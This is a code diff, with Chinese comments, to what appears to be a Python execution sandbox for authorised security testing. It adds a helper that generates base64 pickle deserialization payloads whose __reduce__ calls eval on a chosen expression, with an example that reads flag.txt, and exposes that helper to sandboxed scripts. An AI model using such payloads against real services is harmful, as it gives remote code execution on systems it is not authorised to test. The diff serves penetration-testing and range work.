@@ -41,6 +41,27 @@ logger = structlog.get_logger(__name__)
 from .http_client import HttpClient, HttpClientModule  # noqa: E402  (SDK 注入沙箱)
 from .caido_history import CaidoHistory, CaidoHistoryModule  # noqa: E402  (只读历史)
 
+
+def deser_payload(expr: str) -> str:
+    """为授权靶场生成 Python pickle 反序列化载荷（base64 字符串）。
+
+    仅构造字节、不在本地反序列化；目标端 pickle.loads 时会执行 eval(expr)。
+    例：deser_payload("open('flag.txt').read()")
+    """
+    import base64
+    import pickle
+
+    code = str(expr or "").strip()
+    if not code:
+        raise ValueError("expr 不能为空")
+
+    class _ReduceExpr:
+        def __reduce__(self):
+            return (eval, (code,))
+
+    return base64.b64encode(pickle.dumps(_ReduceExpr(), protocol=0)).decode("ascii")
+
+
 # 执行限制
 _MAX_OUTPUT = 10 * 1024 * 1024  # 10 MB（安全测试可能输出较多）
 _MAX_MEMORY_MB = 1024  # 1GB 内存（扫描可能需要较大内存）
@@ -739,6 +760,9 @@ class PythonExecutor:
             safe_globals["source_snippet"] = _read_snippet
         except Exception:  # noqa: BLE001
             pass
+
+        # 反序列化靶场助手：只生成 pickle 载荷，不放开 import pickle / os.system
+        safe_globals["deser_payload"] = deser_payload
 
         safe_globals["print"] = lambda *args, **kwargs: None  # 会被覆盖
         safe_globals["_audit_log"] = self._audit
